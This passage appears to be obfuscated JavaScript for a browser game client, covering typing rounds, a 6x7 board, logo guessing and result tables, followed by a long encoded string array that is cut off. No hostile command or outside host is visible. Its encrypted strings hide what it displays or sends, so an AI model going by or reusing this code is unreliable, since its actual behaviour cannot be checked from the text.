lh=lZ[XW(0x590,'fr@t')][lZ['wi']];if(le[XW(0x546,'5HYK')]==='\x20'){le[XW(0x6d8,'OsLJ')+XW(0x264,'dvqX')]();if(!lZ[XW(0x47f,'p@Rv')])return;lZ['wi']++,lZ['ci']=0x0,lZ[XW(0x20a,'@&Oe')]=[];if(lZ['wi']>=lZ[XW(0x2cf,'6d(!')][XW(0x48c,'(4Sj')]){lu();return;}lY();return;}if(le[XW(0x73d,'oSoz')]===XW(0x4c2,'Pk0w')+'e'){le[XW(0x7a7,'dvqX')+XW(0x71e,'ojA2')]();lZ['ci']>0x0&&(lZ['ci']--,lZ[XW(0x396,'yznh')][XW(0x483,'ojA2')](),lY());return;}if(le[XW(0x41a,'ojA2')][XW(0x7b5,'5HYK')]!==0x1)return;le[XW(0x63c,'L2X0')+XW(0x7e6,')FFq')]();!lZ[XW(0x586,'56Hy')]&&(lZ[XW(0x4ed,'Pk0w')]=!![],lZ['t0']=Date[XW(0x491,'tBam')]()+H);lZ[XW(0x486,'(*e2')]=lZ[XW(0x4b2,'&[uO')]||[],lZ[XW(0x2a6,'IgL3')][XW(0x6fd,'b7Tk')](le[XW(0x555,'yznh')]);if(lZ['ci']<lh[XW(0x79f,'f[vm')]){if(le[XW(0x4e4,'JETt')]===lh[lZ['ci']])lZ[XW(0x5b5,'yznh')]++;else lZ[XW(0x24e,'hv7Z')]++;lZ['ci']++;}lY();}a(L8(0x2d9,'epoH')+L8(0x762,'vNyX'))[L8(0x430,'Epwz')+L8(0x55d,'tBam')](L8(0x5ac,'(X7O'),lC),a(L8(0x42c,'(X7O')+'ds')[L8(0x552,'6d(!')+L8(0x7c4,'epoH')](L8(0x2c4,'OsLJ'),()=>a(L8(0x692,'$O[x')+L8(0x470,'IgL3'))[L8(0x1f7,'yznh')]());function lu(){const Xz=L8;if(!lZ||lZ[Xz(0x447,'XqHP')])return;lZ[Xz(0x753,'(4Sj')]=!![],lw(),k(Xz(0x2e2,'Pk0w'),{'chars':lZ[Xz(0x5a5,'56Hy')],'words':lZ['wi'],'err':lZ[Xz(0x24e,'hv7Z')]}),a(Xz(0x3fb,'(*e2')+'ds')[Xz(0x78a,'f[vm')+'L']=Xz(0x323,'56Hy')+Xz(0x314,'Pk0w')+Xz(0x1f3,'b7Tk')+Xz(0x4ab,'GCsl')+Xz(0x3b4,'Pk0w')+Xz(0x614,'XqHP')+Xz(0x4cf,'IgL3')+Xz(0x7fe,'dvqX')+Xz(0x2e8,'6d(!');}function lK(le){const XR=L8,lh=a(XR(0x7c1,'jAZw')+'ts');lh[XR(0x790,'$O[x')+'L']='';for(let la=0x1;la<=Math[XR(0x624,'hv7Z')](0x3,le[XR(0x58c,'hv7Z')][XR(0x647,'IgL3')]);la++){const lj=le[XR(0x734,'$O[x')][XR(0x64d,'T)BL')](lF=>lF['n']===la),lT=document[XR(0x2d3,'6d(!')+XR(0x4d1,'XqHP')](XR(0x79e,'epoH'));lT[XR(0x253,'(*e2')+'e']='tt'+(lj&&lj[XR(0x3ce,'(*e2')]===XR(0x24d,'jAZw')?XR(0x680,'XqHP'):lj&&lj[XR(0x2e5,'berh')]===XR(0x657,'@&Oe')?XR(0x604,'T#Qe'):''),lT[XR(0x438,'hu(h')+XR(0x2de,'Pk0w')]=lj?'T'[XR(0x7ac,'(4Sj')](la,':\x20')[XR(0x351,'jAZw')](lj[XR(0x69d,'tBam')][XR(0x7da,'vNyX')],'–')[XR(0x231,'hu(h')](lj[XR(0x57d,'hu(h')][XR(0x34e,'*kU(')]):'T'[XR(0x36d,'8ZgV')](la),lh[XR(0x7f5,'AORk')+XR(0x335,'GCsl')](lT);}a(XR(0x619,'L2X0')+'ds')[XR(0x756,'b7Tk')+'L']=(XR(0x722,'AORk')+XR(0x363,'T)BL')+XR(0x26b,'Pk0w')+'\x20')[XR(0x6da,'fr@t')](le['n'],':\x20')[XR(0x715,'b7Tk')](le[XR(0x53c,'XqHP')]?le[XR(0x2cb,'$na7')]+XR(0x4fd,'(4Sj'):XR(0x749,'6d(!')+XR(0x6e3,'*kU('),XR(0x76c,'XqHP'))[XR(0x271,'*M7y')](le[XR(0x585,'AORk')][XR(0x36e,'5HYK')],XR(0x5bb,'JETt'))[XR(0x2f0,'Epwz')](le[XR(0x5ae,'hv7Z')][XR(0x610,'Epwz')],XR(0x505,'@&Oe')+XR(0x276,'&[uO'));}function lP(le){const XN=L8,lh=a(XN(0x46d,'50$x')+'ts');if(lh[XN(0x23b,')FFq')][XN(0x48c,'(4Sj')])return;lh[XN(0x36f,'AORk')+'L']='';for(let la=0x1;la<=0x3;la++){const lj=document[XN(0x252,'CeMw')+XN(0x7ef,'&[uO')](XN(0x71a,'x4Jd'));lj[XN(0x278,'vNyX')+'e']='tt'+(le[XN(0x29e,'OsLJ')]&&le[XN(0x6d2,'mK3K')]?'':''),lj[XN(0x6cd,'IgL3')+XN(0x658,'hv7Z')]='T'[XN(0x70d,'ojA2')](la),lh[XN(0x33b,'b7Tk')+XN(0x6c6,'CKE%')](lj);}}let lS=null;function lE(le){const XB=L8,lh=a(XB(0x81b,'yznh'));lh[XB(0x1f1,'T#Qe')+'L']='';const la=new Set(le[XB(0x7d6,'4&a^')]||[]);for(let lj=0x0;lj<0x6;lj++){for(let lT=0x0;lT<0x7;lT++){const lF=document[XB(0x462,'tBam')+XB(0x52d,'Pk0w')](XB(0x75a,'4&a^'));lF[XB(0x6af,'Epwz')+'e']=XB(0x6b4,'@&Oe')+(la[XB(0x803,'oSoz')](lj*0x7+lT)?XB(0x2d2,'oSoz')+'l':'');const lO=le[XB(0x2aa,'epoH')][lj*0x7+lT];if(lO){const lV=document[XB(0x744,'T#Qe')+XB(0x337,'x4Jd')](XB(0x616,'1yR3'));lV[XB(0x1fc,'56Hy')+'e']=XB(0x71b,'f[vm')+lO,lF[XB(0x4ea,'(*e2')+XB(0x27a,'AORk')](lV);}lF[XB(0x25b,'x4Jd')]=()=>{const Xb=XB;if(le[Xb(0x617,'hv7Z')]===U)k(Xb(0x434,'T#Qe'),lT);},lh[XB(0x72d,'yznh')+XB(0x3e3,'5HYK')](lF);}}a(XB(0x69b,'ojA2'))[XB(0x73e,'T)BL')+'L']=le[XB(0x710,'IgL3')]===U?XB(0x358,'hu(h')+XB(0x260,'(4Sj')+XB(0x54d,'T#Qe')+XB(0x63e,'Pk0w')+XB(0x61f,'b7Tk')+XB(0x801,'GCsl')+XB(0x460,')FFq')+XB(0x54a,'um7D'):(XB(0x240,'berh')+XB(0x329,'IgL3')+XB(0x741,'56Hy'))[XB(0x7ac,'(4Sj')](le[XB(0x6ab,'*M7y')],XB(0x58f,'Pk0w')+XB(0x7ed,')uWI')+XB(0x49d,'x4Jd'));}let lq=null;function lM(le){const XI=L8,lh=a(XI(0x1f0,'XqHP')+'me');if(lq!==le[XI(0x296,'dvqX')]){lq=le[XI(0x3eb,'Epwz')];const lO=(typeof LOGOS!==XI(0x535,'yznh')+'d'?LOGOS:[])[XI(0x5cf,'b7Tk')](lV=>lV['id']===le[XI(0x544,'tBam')]);lh[XI(0x3f9,'56Hy')+'L']=lO?(XI(0x79d,'epoH')+XI(0x234,'AORk')+XI(0x68b,'yznh')+XI(0x601,'oSoz')+XI(0x5cd,'hu(h')+XI(0x77c,'yznh')+XI(0x67a,'Pk0w')+XI(0x694,'50$x'))[XI(0x70d,'ojA2')](lO[XI(0x561,'(4Sj')],XI(0x4ff,'(4Sj')):XI(0x453,'f[vm')+XI(0x7ce,'AORk')+XI(0x580,'OsLJ')+XI(0x33f,'f[vm');}const la=[0x7,4.5,0x3,0x2,1.15],lj=[0x7,4.5,2.5,0x1,0x0],lT=lh[XI(0x46f,')uWI')+XI(0x45a,')uWI')](XI(0x47e,'Epwz'));lT&&(lT[XI(0x222,'CeMw')][XI(0x2c9,'@72g')+'m']=XI(0x503,'mK3K')[XI(0x715,'b7Tk')](la[le[XI(0x536,'um7D')]]||0x1,')'),lT[XI(0x768,'$na7')][XI(0x47b,')FFq')]=XI(0x557,'$na7')[XI(0x249,'Pk0w')](lj[le[XI(0x4d3,'mK3K')]]||0x0,XI(0x33e,'56Hy')));const lF=a(XI(0x517,'ojA2')+'ge');lF[XI(0x5d6,'*M7y')+'L']='';for(let lV=0x0;lV<=le[XI(0x5f3,'CKE%')];lV++){const lx=document[XI(0x2d3,'6d(!')+XI(0x655,'yznh')](XI(0x752,'T#Qe'));lx[XI(0x404,'dvqX')+'e']='st'+(lV<=le[XI(0x58d,'1yR3')]?XI(0x5ed,'mK3K'):''),lF[XI(0x6de,'Pk0w')+XI(0x5bf,'6d(!')](lx);}a(XI(0x4c6,'$na7')+'ut')[XI(0x322,'tBam')]=le[XI(0x70e,'AORk')]||le[XI(0x66c,'*M7y')][XI(0x5e4,'Pk0w')](U),a(XI(0x60b,'5HYK')+'d')[XI(0x23e,'p@Rv')]=le[XI(0x6d9,'p@Rv')]||le[XI(0x4a6,'CKE%')][XI(0x642,'L2X0')](U),a(XI(0x3f6,'1yR3')+'k')[XI(0x79c,'4&a^')+XI(0x6a7,'x4Jd')]=le[XI(0x2cc,'Pk0w')]?XI(0x441,'CKE%')+XI(0x625,')FFq')+XI(0x681,'1yR3'):le[XI(0x66a,'b7Tk')][XI(0x4f6,'GCsl')](U)?XI(0x3d7,'x4Jd')+XI(0x6e1,'dvqX'):'',a(XI(0x4e9,'hv7Z')+XI(0x76b,'fr@t'))[XI(0x237,')FFq')+'L']=(XI(0x65e,')uWI')+XI(0x2da,'hu(h')+XI(0x59e,'*M7y')+XI(0x5be,'(*e2')+XI(0x5ef,'f[vm')+':\x20')[XI(0x351,'jAZw')](le[XI(0x3a5,'oSoz')][XI(0x29c,'T#Qe')](XI(0x51a,'OsLJ'))?XI(0x5fc,'dvqX'):'—',XI(0x704,')FFq')+XI(0x5fb,'tBam')+XI(0x387,'CKE%')+XI(0x7bb,'*kU(')+XI(0x59b,'Pk0w')+XI(0x5da,'L2X0')+'\x20')[XI(0x258,'T)BL')](le[XI(0x564,'XqHP')][XI(0x3bf,'*M7y')](XI(0x5f4,'XqHP'))?XI(0x733,'JETt'):'—',XI(0x4e3,'5HYK'));}function lp(){const Xd=L8,le=a(Xd(0x618,'56Hy')+'ut')[Xd(0x4ce,'f[vm')][Xd(0x76e,'L2X0')]();if(!le)return;a(Xd(0x373,'1yR3')+'ut')[Xd(0x750,'IgL3')]='';const lh=(typeof LOGOS!==Xd(0x38b,'x4Jd')+'d'?LOGOS:[])[Xd(0x6c1,'50$x')](la=>la[Xd(0x409,')FFq')][Xd(0x490,'(*e2')+Xd(0x333,'(*e2')]()===le[Xd(0x425,'AORk')+Xd(0x273,'GCsl')]()||la['id']===le[Xd(0x2d5,')FFq')+Xd(0x4d4,')uWI')]());k(Xd(0x45d,'XqHP'),lh?lh['id']:le);}a(L8(0x633,'CeMw')+'d')[L8(0x60f,'6d(!')]=lp,a(L8(0x618,'56Hy')+'ut')[L8(0x26f,'dvqX')+L8(0x410,'vNyX')](L8(0x364,'IgL3'),le=>{const XQ=L8;if(le[XQ(0x588,'50$x')]===XQ(0x3df,'yznh'))lp();});const lG=ll;ll=function(le){const Xt=L8;lG(le);if(le['t']==='go'&&J&&J[Xt(0x802,'T#Qe')]['id']===Xt(0x439,'x4Jd'))lH();le['t']===Xt(0x68e,'4&a^')+Xt(0x20d,'*kU(')&&a(Xt(0x70c,'1yR3')+Xt(0x6b5,'L2X0'))[Xt(0x25d,'ojA2')+'t'][Xt(0x44d,')FFq')](Xt(0x6ff,'6d(!'),!(J&&J[Xt(0x712,'8ZgV')]===Xt(0x6a5,'p@Rv')));},V(null);}()));function l(){const XJ=['ySoXgSkr','omk4W5L1WPacWQ/dJa','sr3dQeK','gf/dSGJdH8olW6a','W4S/dmkyWRze','W4dcHvhcUSoPW6JdVW','WOZdRSob','W6BdUddcSsOhmb0','W7RcUr1xpW','wbRdSa','WQFdNeGr','ubBcTSoBWOlcHq','mh0TW4xdU8oWa8oa','q8oRWQRdVmkQWOJdKW','W6ddOmkMW7jwW6X6eG','WPNdOCohjIq','W5JcLmk6WQ0','WONdSmofu2ZdKHRcMW','rCoGWRFcSa','WORcTmkixGL5W5W','fajF','omk4W4rMWPG','umoRg8kgW6GTDs4','W7GwhG','W6hdGuJdRa','W7pdISkZ','W73dNSkYWPO','emkMyCosW5G','WQCVaxpdNxCJ','fddcUcBcLdGsaG','WORdSSoaxbHWW7va','W6BdGCkJWPu9','W5NcKN/cKa','qSoXgSkrWRWnDsW','ohCNW6xdV8oDoCo5','WQpcKHFcUX8','W5BcISkSWRtdK1O','W57cImk7','W4tcGCkZW67dLW','fqhdVxSPW7e','WRJcT8kzW5GI','WQNdH0NdKmkfW7FcOYW','W4FcNKa','W4pcI8k+WRddGLS','BWpdTKRcGmoxW7ZcSW','WQldJSomW6C','cxiXW4VdRmok','DbpdUG','W7RdN0FdGG','wutcHqqcWPtdSW','fmkTiq','WRBdH04','W4XZW4RcSmktWPGMW60','WP3dR8oetHG','WQFdMX1SBG','W4tcICk3WPzxWRyIWO4','W7CXhCkyWRzs','W75nWO3cJ8oPW60','xSoesa','WRhdHqzGEq','W7ZdJ8k6WPe','sbTKwmo5W4uuW5e','tK/cGG','gbqQgIX3W7ddLG','zCktWRGVWR3cKSo0WRm','BCkktW0SWRFcNG','kx8IW5NdOmowma','W45SW5tcUW','i8kYW49WWPGo','WQlcNG3cPX4ecvK','W4hcLfe','W4FcJCkXWQq','W7uRe8oEWRPyWPRcVW','WQddMbnOz8kf','gSk5DCkrWPNdHKr/','eCoJESk4EGhcLG','W7eycmkj','WRldIK4wW5JcVW','WR/cNXVcPrmRaW','W74WcG','W7pdNSkNWPe/aSkqdW','W5dcKCk6WRddHq','sWFdVfxcPSok','qCoAe8oHWOxcOCouWQa','WRpdKHPQECkbWO3dGq','Ab7cOmouWOlcMq','W6ddHv7dM8kuW77cRgK','sSkwxgHuWQu','mhCMW47dVCori8o0','fCo3CCk5W4b1W4u','o2yWW5K','cSoKnSk6','wmo7WQWz','W7FcM8k9EG','WRSPi37dGhW','xSoyeCo0WONcSmom','ohCN','WOxdPCoBmJxdMa','x8oxh8o9','WO/dNKpcUmo8W4FcTxq','uCoSeCkwW70BFq','FCozeCoZWOxcT8kh4Oo1','W7pdUCk1W7fjW4C','WRFdMbbQjSkqWPJdIa','WRJcS8kzW4i','dCkzaCoOWOhcVCkzW50','xmo3WQ8u','hCk7FCkjW5ddHav4','W6BdPtVcSZ8w','WRJdMbDKBSke','WRL3W6rLW47cVmk6Aa','BXpdVfa','W6JcMmk8B10','wmoXcW','W7VcJCkSWRFdK0BdS8oW','bcT6WOhdL8oR','s8oHWResWQZcTa','W6ZdNGVcUrSMvG','kXfaW4JdT8kN','taBcOSoAW4RcISkJWPW','W5BcLwFcNspdG8olja','WPRdSmouoW','WRldImonW70i','W6RdH0NdGCktW5FdQh8','WR8YW7P+W5NcQW','W6ddRdtcPtiw','WQxdISoVmHtdGbFcNG','W5RdUmoD','omk4W5L7WPemWOVdJa','W6JdHarUzCoaWPRdIa','sCo3gSkqW7qq','W5xcGSo8','mxONW4tdRmow','g8o2WPKHW4S','DmkdBhP4WRm','grm4fZ18','xSoFga','gHxdJ0fzWRpdOID9WQvr','kbpdQa','ErpdUKRcRmow','WOVdRmourxhdUdJcNG','WRJcT8kbW4aI','WO7dPCobec3dLqJcHa','W7bgwmo4tZS','WP3dR8ohla','q8oHW7ZdOSkjWOBcMHS','W7qzfCkBW6lcO30x','W59MW4NcOmkrWOGw','r8o8WR4FWQRcPq','bmkHprRdTmoD','W5FcVmkAjJhdKqVdNW','WRNdOCoxvGLN','WRFdMXv8EmkSWPddLW','u8othG','rKdcGHLdWPa','yCkHwLK','cCoYyG','j8kcq1fSW4ZcQsy','W5JcMNZcKq','W4/cJMlcNa','qCkgpc8','WQVdMvmnW5lcTva','W68Sf8kfWRPxW4FcUW','W7ZcPH1ypYxcTI8','W6/dO8kLW6nCW7fVhG','WR7dIe4x','W7ddR8k1','cCk+jG0','WQCPiJRIGReYnvO','WPRdSmofwxRdRGJcTW','cCkVpHW','WRxcGXtcQam','x8ofbCo9WPi','WR4JW6v4W4hcQCkNlG','W6TdWO/cMCoT','BqFdOKVcPG','W6hdMSk2WOa0','W7VcVq4','W6pcM8k9Ea','drvaW4/dS8kS','bmkImGRdPSoLs8o2','qCoGWReuWR/cImkCWQm','W4BcN1hcVSo8W4ddPYK','W6RdOmkJ','W4dcLelcOCo4W5RcPJS','frmQ','W6efd8kAW67cSduA','oITLWO8','xe7cHbvdWPtdQqW','W7GYh8kaWQb6WOpcUq','W7ddM8kJWOa+ca','tCkUWRSeWQJcRmoM','W7LlWPdcJCoQW7u1rq','mc9M','WRKLW75NW4BcR8oJja','smoWWRpdSCk3WONcGXO','lNWXW4tcS8ky','kCkVW4u','W4dcHv/cUmoU','sWVcQ8otWOi','kSk/W48','W7BdGSolW6XAW6/cHMi','W6PhWPhcICoS','WRizW7C','W5VcI8kIWO9CWR04WR4','dWjBW44','p8kPW4j5','n3yIW5i','WRWYiJO','imkCwea','lxy7W5tdISoxoCo5','W6bqbCknEW1hjq','WQNcTSklW5u','rmoWWQ3cPq','WR0Vma','wr3cVSoAW4FIG7/dOmkn','cWhdLLfoW4dcVbm','cSkymHxdOmomuq','lCkdq1PkW6hcHr8','W4xdQ8otvZhdQ0JdMa','WRKYW69LW6ZcOCkGpa','W5LQW5FcVmktWPTiW7y','j8kisfPQW63cIri','kG7dRhWLW6dcOG','xWhdRua/','wXdcVmoCWOBcNW','W4nMW47cOSksWO4o','tXhdSKKQDW','CGRdQG','WPJdUCof','W4LMW5K','umknwhHLWQr1','W5VcMftcRmo4W4C','WR/dJ8oqW7TAW4lcVfS','W63cUW1xl23cNdu','W6ZdHK3dNmku','q8o9WQ7cS8kSWPpcUaO','WQ3cRmkBW5K0','W7FcMmkYzf3dLHRcLq','W4rTW5tcSmkpWRqXW4G','W57cISkXWQBdHgddGSop','bmkHnXZcUmoAtSoQ','dSo+DCkVEZa','WOBdRSoguqv2W5S','W7BdUJtcVN4raqG','fbqO','fcVcRW','W7pcNmk2CW','WRZcNHVcOH8S','c8o5BCkJEIxcTGe','W5/dTCop','br8KbXT9WRpdHG','hSoUtSkSWRPOW7VdTq','uCoTwCkL','WRRdHmoqW7LCW6i','bCkSESkyW43dJq','rSocdZ7dMSoEkSkc','W4vydSkwFW','WRJcNGBcGG','W4lcMSk+WPvx','W6iyfmki','WQpcHrNcUW4jha','ESkcWRy8WRZdNmoPWPK','hJpcVIFcJG','W5dcNvhcU8oUW6xdOJS','hSk9W60MWRtcJ8kkWRNdKW','WOmHnxhdGga','W6tcM8k9FGBdHa','WQ4LW7jWW5VcQ8klja','fr8OeJf+','y8kEWQuJWQ3dL8kWWR4','smoWemkrW6m2ra8','W5RcNvq','trhdOv5MBSkcW5y','WPVcOSkkW4CIBq','W6BdNmk+WOi4b8o+fa','WQFcPSkwW4SZDW','oSkdxuC','xmoHWPKyWRxcPCkS','mxOTW5tcPmokomo6','W4pcGCkNWRFdTuFdUmo2','WRGBa8kkW7m','kYK1W4hdU8kqESkG','qCo3WRhcQCkWWOpdIq','aa7dU3u+','W4NcR8kf','W4lcMSkNEbu','W5PxfmkkBGrHpq','WRKUW6D0WOlcUSkRoW','WRVdMrHMzCkf','tSo4xSk/','BSo0s8k/W79WW7FdOG','vCoGWQZcTCk7WPtdNH8','iCkks1H3W6RcMa','fcZcVG','xKTqW4ldSCk+WRSI','W5ZdPmoce8kg','jatdQW','jdHNWO3dGmo8WONdLG','v8obgci','eXLwW4FdT8k7','WRxdHaCYkCknWOZdKa','sCo4qCk4','WPNdPCoxhsf8W55f','WRldMazkASkdWPe','FSkFWRqTWRxdLW','uSoGWQBcQmkDWOJcNrS','W7HmWPC','B8kEWQC','bHmYmd1+WRhdGq','W7qhfSkjW6NcTvSB','WRNcNXBcRaGaphy','mSo2ACkHAZi','iZPL','gSkQzSkqW5xdIwb7','nYvSWO/dOmo2WO0','umoef8o5','WRldGmokW79BW6/cNa','cGvxW5ddPSk8WRm+','zCkfWQC','W5LXW5pcO8kuWP1iW6O','dYFcQYZcNG','W7VdGSkZ','sWFdVfxcPSokWRlcRG','qCoXwCk4W6LsW7VdOW','W5BcL1hcVCoXW50','W60/eSkgWRy','s8oIWR4cWR7cJmkHWP0','W6RdJGy','W6ddSIu','W7hcI8kQWRe','fbzuW4/dU8k7WRK','W5xdUmofgokdLmoVDaC','fCo4ACkU','aSkJnHFdOq','WPhdSmomtWLX','pCkjx117W7FdKaq','la3dV38+W7FcGHC','W4XNW54','eHxdJKzyW5hdSGH2WOLLiG','WRxdHWrQzCkeWRRdJa','jWhdRhSRW7hcPGC','vCoedW','W7eKW6DWW4hdRSkTja','W7uXcq','W6X2W4NcOCkuWPi','dXvbW5FIGRtdQCoZiW','W6/cMMpcNZldLa','hrVdQGWQDCkdW4m','A8kjWRy44Oo/WO7cSSkU','W7pdQYFdUhnpbra','W5NcLmkQWRC','fx7IG49PWOOLfbe','W7JcTrvC','cSo2Aa','WQVcKL0EW4FdQ0OX','W5TIW4JdVCoqW5eeW7a','W6mUf8kbWRzsW4q','b8kOECkA','W5pcGCk8WRhdJ1JdOG','b8kMyW','FGJdUG','W6tdRJe','crvFW4ZdPmkW','W5xcN8k2WQveWR04WR4','mq/dVW','W6xdHeVdMCkfW78','cmkGpXddU8om','e8oAlseVW7LHgdtdLmoAyG','CCo/dmkFW7qm','W7hcPa1n','WR4JW659W4O','gSk9E8kpW4O','WRuYkhC','W55MW4JcO8kyWO5iW6a','W7ldOZVcVJSq','umklC3HZWQy','dSo4FmkLiYNcJbG','WONcQmkjqNddVqNcKG','cSkEW7G5WROJWO4','qCkmAG','t8oXcq','WP3dUCovwef9W5Li','W77dGCkWWPT8amkHbG','W7BcUHzCoqJcPW4','WRRdLHLQ','tCoQW71pWP7cTCkQWOm','WOpdSSokrw3dLc/cUW','vSoFgd/cMq','W6BdGCkN','WOZdS8ohvwW','wCoFfSo8WOxcVq','wW55xmoJW4i/','vbpdRfHXlCoCWOC','W4FcLeJcVmoEW4BdPtW','r8koF2jUWO9WhW','W65bWOZcNSoT','W4Dlc8kvCWa','EWrHu8oZWOe','WOFdR8os','W6pcKelcO8o4W5S','WRRdGHLTBSks','mWhdVtHHWQ7cUrm','W77cSbW','W6ZcTXDllG','uSoQh8kgW6u/za','vbRcVmoyWPpcGW','osT8WOlcN8o2WORdKq','WQtcIaJcRa','WOVdTCod','sKxcKG','mwbUW4e','oge3','FahdT1GIDq','bHuUfYS','ASoQWR3cT8k7WOpdK+kbUW','hCkSBmklW7RdIKzQ','W6FdUCkIW60','W4/dPmoodmkgWRO0gG','s8ksE38','hru+ese','kmk0W49XWRqoWRpdNa','WQldLGyNjSonWONdHq','WONdSmobqw3dUr/dJa','r8knCh89','WQBcOSki','ySkrWQa','eWmFW5m','z8kzWR0VW7tdKmoYWRW','s8ksANHYWQ9I','BSkzWQaRWRVdNSo4WRK','iSkPW5HGW5m','ECkFWR88WRZdLG','omkVW5j4WPG','WPFcJCkSW6pdLuddT8oV','jmkUW4vWW4C','uSo9eCkgW7q','WQqwW5VdM8k+WQGIswRdT8oNCa','W55WWOFdT8kqWOKrW6a','D3qIW43dRmkviCoK','WRVdGmokW7yfW6BcH3u','WR/dHSowW6O','uSoifdy','W7VcTqXyocxcHW','WOJdPmor','uSozfSo9','W6LlWO7cHCoMW759uG','amo2FW','W5bwdmkaEXu','baZcOSoEWONdI8kJWPm','xCozfq','WQpdTrT3nSocW4NcHa','gSk9DCklW5W','W6ddPdBcOICsaq','W5RcN17cRCoVW6hdNWu','is9K','W6mEa8kBWQO','W5pcKCk6WQ8','W5dcMvNcPmo5W5VdRIy','WQxdQCogistdNGdcKW','qCoXwCk4W6LqW7pdVq','W783dCksWRfAWO/cRG','W70EaSkiW6lcVW','dCofaSo5WO7dS8oeWO0','W6ddNmk4WOy','aSk6jXW','W6/cOqTr','W7xcKCk+FbpdKX4','WRhdHrHUCG','WOumwSowl1zDeCoRWOy9uW','FW/dUa','W51VW5VcRmkyWO4w','sGr6xSo2W5u','vCoQWRlcQSk7WOm','W5BcGmk7','W5FcLmk2WOuFWRS6WQ8','WP02W6v6W4RcVa','vmoFdW','WRK4W7b2W4pcQW','WQddJGrQjSkiWPddGa','rCo/cSkv','kmkPW451WOKfWOBdHq','xHJdPv84vCknW5O','omk+W4Xv','qSo5WRq','dCkVcCo3WRvTW6ldSq','gajxW4ldPSkWWPK8','lCkdq1D/W7a','W4dcNSkQWPrXWRC4WR4','wH91sCoY','WOBdRSowosJdKW4','WQFIG6ddSW','W6BdPJtcOY0Uhai','WRuVkw7dTNS9wG','de7dPmkkW5pdNSoWWQ/cT8kUWPCZW4y','W77cMmk2iexdKXNcNa','aX89','q8oidtBcLSol','WOJdSmovwajXW7ne','B8kwWRi/WRxdHG','y8oOs8k/W7nW','qmoPWRhcS8kS','vCo7bSkaW5irFJy','FSkvWQS+WPRdNCoZWQK','BSkvqKe','W4ZcJ3dcGcldLCkP','ta82a8odW4qKW40','WORcRCklW5SIBuFdJW','uCk9wCkNW6H7W7pdTa','qSkQo8o1','A8kuWRCpWQ/dL8oZWQK','W5zxfG','WRddHLqCW5BcPq','x0tcJGuTWO/dRHq','gI3cVG','WQtcMbxcObqVruG','W7hdGSk2WOCIkmkYcG','bSkGBq','W6RdMu3dK8kuW77dHga','nYzPWPNdGCoxWPVdIa','D8kOW5T1WPnaWRddNq','WR3dMXa','wqhdOua','mrNdV3vHW7FcRae','W6ddHqJdK8oaW7/dTgK','WR/cUSkiW4K','W7fnWOhcJSoXWRqJvq','oN8IW5pdUSo0pSo+','c8k9EG','WRldMCkLWPS/aCoZbG','WPFdLmonW6PbW6q','W7FdNmkLWPSJ','EaNdOf3cOSom','qCoAe8oHWOxcTW','xSogf8o2','vmo8vmkIW74W','xSoDdtxcMCoxk8kv','tq56','aSkSBCkBW5BdKKy','W7G2f8kFWRDeWO/cPa','WRlcHaVcSa','gb9CW4ddS8kH','umkhzMvEWQ5/bG','vCoictVcNSoE','WRKUW6D0WOlcUCk+jq','WQJcR8kzW580urZcGG','yGNdUXpcSW','WP/cSCkrW5OUFL3cRq','W6BdPJRcOZS','zSkFWRqLWPddLG','WOFdR8oc','W6hcHSk8Ca','W7VcSrS','WRpcNHtcPGG7','WQ7cRCkm','W7BcUHTvpItcLJa','WQFcRmkAW44+taNcJG','W4pcKSk8WPm','W73dJLddHSkJW7tdR3G','w1xcHq','WQFcTgNdVY0sfb8','r07cLbmxWRpdTae','ru7cGq','W7tcGCk3EqldNLVcLa','ddhcQs3dLYuzcG','ErpdQa','W5tcImk+WRddHwtdV8oX','nGxdVxKPW7ddPay','WPeSW4NcPCkCWPjBWO8','qmoYwCk5W74','W6ldH8k4WPO','lCkEsfvQW6hcUaC','W4dcLf7cRa','W6ddPZdcVIO','WR/cUXzviI7cLG','sCo9WQXmW6/cP8kGW4m','W4pcLmkGWOqFWRe4WRO','WQpcHbRcVryT','WRRdH0W','WQRcS8kiW4KPEZ7cHW','WO/dV8oqt23dNrFcMG','WR8VjxJdNa','W7FdPCkQW6HlW4u','WRpdJmoBW7bC','qqjWwCoYW48','oJvHWO7dLCkwWPe','WQ7dNCkNWPu/rSkWcW','WOtdS8ot','q8oth8o3WPBcTG','W73dHfG','W7a7bW','AWldTHm','iSknfZe','tX/dOv5I','sCoRWRlcTCkWWOi','W5FcL8k7WOnz','W6ufa8kAW6lcV2W3','WO3dQCot','D8o0W5HKWPWoW73cLq','gbqQgIX3WPldHa','mrldRN4/W6xcPGa','WRddHvSmW4tcNrCY','tXBcVmorWOlcMq','rqr3vSoYW4u','WRS6g8kqWR9FWOtcRW','bCo2AW','WQqVnx7dLG','W6RdOSkGWQfdW41PxW','WQldMmooW7SfW6/cHNi','qSoGCSkKiYpcHWq','WRaYiNVdKxCcuW','a8kRia3dP8ogwW','W4FcNNZcP8oQW4ZdUqS','tCoXhmkwW6GTzcm','uSoceZNcLSog','W53dVCokdmkbWP06gq','vSoKsmkUWRD2W7VdTa','W4Pvb8oEoajbjW','gdhcVYZdGgW','W5FcLCkHDGldGG','A8k6W5X1WO8eWQBdJq','tavG','ph0N','ySoygt7cKSoCzCkf','cWvbW4S','xrjKwmoZ','WRRdMam','kZ/cQslcNZ4','rSoFhmo2WOxcOq','WQhcRmkrW4i','kCoYyG','WQmHksq','W6ZdHvW','W7WzcmkjW7xcMuW+','WQNdJ13dL8km','eCk3EmkLAIxdJa','WPVdPCoixbH2W5G','WOBdUCocva','W7FdQCk/W7vMW411cW','W6ddO8kPW6jeW5y','c8kcwvfSWQtcHaq','W7C7emkuWQDE','W6/cVrzE','e8k7ia','sapdVfFcPSolWQJdPW','oYrRWOBdM8o6WPe','sHVdTKG','oCkOzSkuW5ZdLW','qe1KqwSNW63cIXuXWPrQFKu','W5lcHL4','WRK+W7P4W4hcQCoJoW','oSkfqffSWQNcIWO','W6JdJ0W','qmoRWR4vWQJcSSkBWO0','W5XxdSkkDaq','WPtIG6/dSG','hCkMzmkm','b8oXESk/yJq','i8oIAmk+zY4','gqvbW5O','WQ7cSmklWOWKCbNcIG','eZFcVY3cNYi','WRhdMqa','rCo3dCkvW7msDsy','W4dcKL/cUSo4','WPddPCojuqnI','W5ZcLh/cLZBdKG','dmkVDCkkW5xdKq','WRJcT8krW4jU','WQCTdSksWR0i','W5VdQCokhmkg','dCoEdtVcMCksnSkv','WRJcTSkAW5GREG','W4NcQmoksbG8','W4WJW5NcUSktWPiaW6y','sbHNamk1W4WIW40','W6VcM8kWDGldLa','vmoehSo5WPK','W73dHe/dLCkmW74','fmk6kHxdSmkuamoM','uSoAe8oRWPpcN